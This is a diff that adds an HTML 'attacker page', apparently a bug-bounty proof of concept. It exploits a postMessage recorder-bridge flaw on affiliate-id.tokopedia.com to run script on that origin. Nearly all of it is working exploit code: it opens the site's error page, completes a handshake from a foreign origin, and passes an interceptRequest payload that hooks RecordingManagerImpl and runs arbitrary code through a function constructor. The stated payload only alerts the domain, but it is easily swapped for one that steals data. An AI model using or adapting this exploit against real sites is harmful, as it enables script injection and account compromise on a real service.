@@ -1,0 +1,82 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow">
+<title>Hunt 22521: bytereplay recorder bridge on affiliate-id.tokopedia.com</title></head>
+<body style="font:14px/1.45 system-ui;margin:16px">
+<h1>Attacker page (tanknight.blog)</h1>
+<p>Shows the recorder-bridge flaw (same root cause as finding #40) also works on affiliate-id.tokopedia.com: the popup at /platform/errorpage answers the postMessage handshake from this foreign origin and runs a script on its own origin. Own test account only; nothing is stored or sent anywhere. The script only posts a marker back to this page and calls alert(document.domain).</p>
+<button id="go" style="font-size:16px;padding:8px 14px">Open</button>
+<pre id="show" style="background:#f4f4f4;padding:8px;white-space:pre-wrap"></pre>
+<script>
+(function(){
+  var T0=Date.now(), log=[];
+  var ORIGIN='https://affiliate-id.tokopedia.com';
+  var PAGE=ORIGIN+'/platform/errorpage';
+  var SINK=ORIGIN+'/i22521sink/';
+  var MAIN="try{(window.opener||window.parent).postMessage({i22521:'ran',domain:document.domain,href:location.href},'*')}catch(e){};alert(document.domain);";
+  var INTERCEPT='(' + function(code,B){
+    function tell(s){try{fetch(B+encodeURIComponent(String(s)).slice(0,180),{mode:'no-cors'})}catch(e){}}
+    try{
+      tell('eval-ran');
+      var P=RecordingManagerImpl.prototype, orig=P.on;
+      if(!P.__h22521){
+        P.__h22521=1;
+        P.on=function(ev,fn){
+          try{
+            if(typeof fn==='function'&&!P.__d22521){
+              P.__d22521=1;
+              tell('hook-fn:'+ev);
+              var F=fn.constructor.constructor;
+              new F(code).then(function(g){
+                tell('got-g');
+                try{g();tell('called-g')}catch(e){tell('call-error:'+e)}
+              },function(e){tell('construct-err:'+e)});
+            }
+          }catch(e){tell('hook-error:'+e)}
+          return orig.call(this,ev,fn);
+        };
+      }
+    }catch(e){tell('eval-error:'+e)}
+    return function(p,h){return {path:p,headers:h}};
+  } + ')(' + JSON.stringify(MAIN) + ',' + JSON.stringify(SINK) + ')';
+  function L(s){
+    log.push(((Date.now()-T0)/1000).toFixed(2)+'s '+s);
+    document.getElementById('show').textContent=log.join('\n');
+    document.documentElement.setAttribute('data-h22521', log.join('\n'));
+  }
+  var st={w:null,hs:0,timer:null,t0:0};
+  function post(type,payload){
+    st.w.postMessage({topic:'bytereplay.bridging',message:{type:type,payload:payload===undefined?{}:payload}}, ORIGIN);
+  }
+  function start(){
+    L('send InitRecorder');
+    post('InitRecorder',{options:{interceptRequest:INTERCEPT}});
+    setTimeout(function(){ if(st.w&&!st.w.closed){ L('send StartRecording #1'); post('StartRecording',{parent:'h22521',refType:'iframe',meta:{}});} },400);
+    setTimeout(function(){ if(st.w&&!st.w.closed){ L('send StartRecording #2'); post('StartRecording',{parent:'h22521',refType:'iframe',meta:{}});} },1600);
+  }
+  window.addEventListener('message',function(e){
+    var d=e.data;
+    if(d&&d.i22521){ L('REPORT FROM PAGE MAIN THREAD origin='+e.origin+' '+JSON.stringify(d)); return; }
+    if(!d||d.topic!=='bytereplay.bridging') return;
+    if(e.source!==st.w) return;
+    var m=d.message||{};
+    L('recv origin='+e.origin+' type='+m.type);
+    if(m.type==='internal.connected'&&!st.hs&&Date.now()-st.t0>1500){
+      st.hs=1; clearInterval(st.timer); L('bridge accepted foreign origin '+location.origin);
+      setTimeout(start, 800);
+    }
+  });
+  document.getElementById('go').onclick=function(){
+    log.length=0; st.hs=0; st.t0=Date.now();
+    st.w=window.open(PAGE,'h22521w'+Date.now());
+    if(!st.w){ L('popup blocked'); return; }
+    L('opened '+PAGE);
+    clearInterval(st.timer);
+    st.timer=setInterval(function(){
+      if(st.hs||!st.w||st.w.closed){clearInterval(st.timer);return;}
+      try{post('internal.handshake',{})}catch(e){}
+    },250);
+  };
+  L('ready on '+location.origin);
+})();
+</script>
+</body></html>
